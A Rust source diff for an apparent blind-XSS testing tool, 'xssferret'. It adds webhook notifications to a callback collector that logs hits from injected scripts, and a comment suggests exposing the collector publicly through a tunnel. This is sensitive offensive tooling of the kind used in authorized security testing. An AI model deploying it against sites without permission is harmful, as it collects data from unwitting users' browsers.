@@ -53,14 +53,35 @@ fn lookup_label(path: &str) -> Option<String> {
         .and_then(|(_, v)| v.get("label")?.as_str().map(|s| s.to_string()))
 }
 
+/// POST a hit notification to a webhook (Slack/Discord/generic JSON:
+/// `text` + `content` fields for chat webhooks, full hit under `hit`).
+pub async fn notify_webhook(client: &reqwest::Client, webhook: &str, hit: &serde_json::Value) {
+    let label = hit.get("matched_label").and_then(|v| v.as_str()).unwrap_or("-");
+    let path = hit.get("path").and_then(|v| v.as_str()).unwrap_or("/");
+    let text = format!("[xssferret] Blind XSS hit! label={label} path={path}");
+    let payload = serde_json::json!({ "text": text, "content": text, "hit": hit });
+    match client.post(webhook).header("Content-Type", "application/json").body(payload.to_string())
+        .timeout(std::time::Duration::from_secs(10)).send().await {
+        Ok(r) if r.status().is_success() => println!("[*] webhook notified ({})", r.status()),
+        Ok(r) => eprintln!("warning: webhook returned {}", r.status()),
+        Err(e) => eprintln!("warning: webhook notification failed: {e}"),
+    }
+}
+
 /// Minimal HTTP collector: logs GET/POST hits (with token->label lookup)
-/// to blind_xss_hits.jsonl and replies with a JS no-op.
-pub async fn listen(host: &str, port: u16) -> Result<()> {
+/// to blind_xss_hits.jsonl, optionally POSTs each hit to `--webhook`,
+/// and replies with a JS no-op. No built-in tunnel: expose it yourself,
+/// e.g. `cloudflared tunnel --url http://localhost:8000` or ngrok, and
+/// use that public URL as the blind callback.
+pub async fn listen(host: &str, port: u16, webhook: Option<String>) -> Result<()> {
     let listener = tokio::net::TcpListener::bind((host, port)).await?;
+    let client = reqwest::Client::new();
     println!("[*] Blind XSS collector listening on {host}:{port} (hits -> {HITS_LOG}, tokens -> {TOKENS_DB})");
+    if let Some(w) = &webhook { println!("[*] webhook notifications -> {w}"); }
     println!("[*] Ctrl+C to stop");
     loop {
         let (mut sock, addr) = listener.accept().await?;
+        let (client, webhook) = (client.clone(), webhook.clone());
         tokio::spawn(async move {
             let mut buf = vec![0u8; 65536];
             let n = sock.read(&mut buf).await.unwrap_or(0);
@@ -87,6 +108,9 @@ pub async fn listen(host: &str, port: u16) -> Result<()> {
             use std::io::Write;
             if let Ok(mut f) = std::fs::OpenOptions::new().create(true).append(true).open(HITS_LOG) {
                 let _ = writeln!(f, "{hit}");
+            }
+            if let Some(w) = &webhook {
+                notify_webhook(&client, w, &hit).await;
             }
             let _ = sock
                 .write_all(b"HTTP/1.1 200 OK\r\nContent-Type: application/javascript\r\nAccess-Control-Allow-Origin: *\r\nContent-Length: 5\r\n\r\n// ok")
